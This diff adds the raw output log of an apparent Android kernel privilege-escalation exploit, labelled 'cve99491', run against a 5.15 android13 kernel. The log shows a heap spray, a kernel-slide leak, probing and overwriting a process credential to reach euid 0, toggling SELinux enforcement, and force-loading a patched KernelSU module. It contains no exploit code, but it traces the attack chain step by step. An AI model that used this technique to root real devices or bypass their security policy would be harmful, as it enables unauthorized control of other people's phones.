@@ -1,0 +1,63 @@
+[*] spray=4096 spread=300ms
+[+] worker.func = 0xffffffde40b76cc0  slide = 0x1e37400000
+[*] trace pairs=8
+[+] child 12536 cred = 0xffffff8006b43480 (direct vals path)
+[*] probing 8 cred candidates (first=0xffffff8006b43480)
+[*] cand[0]=0xffffff8006b43480
+[*] cand[1]=0xffffff8006b433c0
+[*] cand[2]=0xffffff8006b433c0
+[*] cand[3]=0xffffff8006b433c0
+[*] cand[4]=0xffffff8006b433c0
+[*] cand[5]=0xffffff8006b433c0
+[*] cand[6]=0xffffff8006b433c0
+[*] cand[7]=0xffffff8006b433c0
+[*] cand 1/8 try 1 euid=0
+[+] live cred 0xffffff8006b43480 via euid oracle
+[*] cap_effective=0x5000e0005000e cap_bnd=0xe
+[ksu] preprepare ko_patch slide=0x1e37400000 release=5.15.197-android13-8-00017-g6a42d5ffa908-ab15936251
+TRACK_THRONE=patched track=0x81b8 adrp=0x81fc ldr=0x8200 rd=x0
+NOENFORCE=absent
+PATCHED=247 MISSING=0 VERMAGIC=5.15.197-android13-8-00017-g6a42d5ffa908-ab15936251 SMP preempt mod_unload modversions aarch64
+[child] avc trigger open=1 errno=0 fsuid=0 node=0xffffff8041566990
+[*] avc: round 1 open=1 errno=0 fsuid=0 node=0xffffff8041566990
+[child] avc retry enforce=0
+[*] avc: flags retry 1 enforce=0
+[+] avc: shell setenforce granted
+[*] releasing child (flag-gated)
+[*] ksu stage finished
+---- /data/local/tmp/cve99491.ksu.out ----
+CHILD_FINAL pid=12536 uid=2000
+KSU mode=inline slide=0x1e37400000
+[ksu] inline uid=2000 euid=0 slide=0x1e37400000 syms=/data/local/tmp/ko-syms-5.15.178.txt enforce=0
+[ksu] permissive: skipping ksu_file label
+[ksu] finit_module=0 errno=0 enforce=1
+[ksu] enforcing restored after finit_module: 1
+[ksu] module live
+[-] ksu: /data/app/~~lKNqESKJIIHMeK3ZqwE4mg==/me.weishu.kernelsu-KOAz7hEnVKwFRNh1zc-cpQ==/lib/arm64-v8a/libksud.so missing
+[ksu] userspace failures=-1 module=1 enforce=1
+KSU_DONE rc=-1
+
+---------------------
+---- /data/local/tmp/cve99491.out ----
+CHILD uid=2000 euid=0 gid=2000 pid=12536
+ctx=u:r:ksu:s0
+CapInh:	0000000000000000
+CapPrm:	0005000000000000
+CapEff:	0005000e0005000e
+CapBnd:	000000000000000e
+exec_status=0 (0=ran, status<<8 =failed, low7=signal)
+
+---------------------
+---- /data/local/tmp/cve99491.exec.out ----
+Enforcing
+
+---------------------
+---- /data/local/tmp/cve99491.sh.out ----
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid),3012(readtracefs) context=u:r:ksu:s0
+---
+Enforcing
+---
+u:r:ksu:s0
+---------------------
+[+] child shell exited status=0
+[+] done
